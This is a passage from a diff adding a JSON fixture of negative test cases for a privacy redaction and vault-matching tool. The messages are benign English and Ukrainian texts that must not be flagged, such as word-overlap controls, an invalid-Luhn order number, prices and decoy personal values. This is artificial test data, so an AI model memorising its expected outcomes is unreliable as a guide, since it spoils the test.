+      "mode": "vault_unlocked",
+      "expected": false,
+      "notes": "Ordinary English message with no Vault markers.",
+      "text": "Thanks for the quick reply, we can meet near the metro station at 18:00."
+    },
+    {
+      "id": "vp-neg-03",
+      "category": "vault_and_privacy",
+      "mode": "field_keyword",
+      "expected": false,
+      "notes": "Substring-overlap control: dinner/winner/spinner must not match keyword 'inn'.",
+      "text": "dinner winner spinner configuration"
+    },
+    {
+      "id": "vp-neg-04",
+      "category": "vault_and_privacy",
+      "mode": "field_keyword",
+      "expected": false,
+      "notes": "Substring-overlap control: adobe/wardrobe must not match keyword 'dob'.",
+      "text": "adobe wardrobe furniture"
+    },
+    {
+      "id": "vp-neg-05",
+      "category": "vault_and_privacy",
+      "mode": "field_keyword",
+      "expected": false,
+      "notes": "Substring-overlap control: session/lesson must not match keyword 'ssn'.",
+      "text": "session lesson notes"
+    },
+    {
+      "id": "vp-neg-06",
+      "category": "vault_and_privacy",
+      "mode": "field_keyword",
+      "expected": false,
+      "notes": "Substring-overlap control: compass/passenger/passport must not match password keyword.",
+      "text": "compass passenger boarding"
+    },
+    {
+      "id": "vp-neg-07",
+      "category": "vault_and_privacy",
+      "mode": "sanitizer",
+      "expected": false,
+      "notes": "Invalid-Luhn 16-digit order number should not trigger payment card redaction.",
+      "text": "Номер замовлення 1234 5678 9012 3456"
+    },
+    {
+      "id": "vp-neg-08",
+      "category": "vault_and_privacy",
+      "mode": "sanitizer",
+      "expected": false,
+      "notes": "Standalone 3-digit price values without CVV context must not be redacted.",
+      "text": "Ціна 450 грн, доставка 120 грн"
+    },
+    {
+      "id": "vp-neg-09",
+      "category": "vault_and_privacy",
+      "mode": "sanitizer",
+      "expected": false,
+      "notes": "Ordinary dates without card context must not be redacted as card expiry.",
+      "text": "Зустріч 12/25 скасовано, перенесемо на вівторок"
+    },
+    {
+      "id": "vp-neg-10",
+      "category": "vault_and_privacy",
+      "mode": "vault_locked",
+      "expected": false,
+      "notes": "Decoy-only values must not trigger locked Zero-Knowledge Vault match.",
+      "text": "Оксана, 2987654321, Дніпро"
+    },
+    {
+      "id": "vp-neg-11",
+      "category": "vault_and_privacy",
+      "mode": "vault_unlocked",
+      "expected": false,
+      "notes": "Decoy-only values must not trigger unlocked Vault match.",
+      "text": "Оксана, 2987654321, Дніпро"
+    },
+    {
+      "id": "vp-neg-12",
+      "category": "vault_and_privacy",
+      "mode": "sanitizer",
+      "expected": false,
+      "notes": "Benign marketplace message must produce zero redactions.",
+      "text": "Добрий день, підкажіть будь ласка чи є гарантія на ноутбук?"
+    }
+  ]
+}
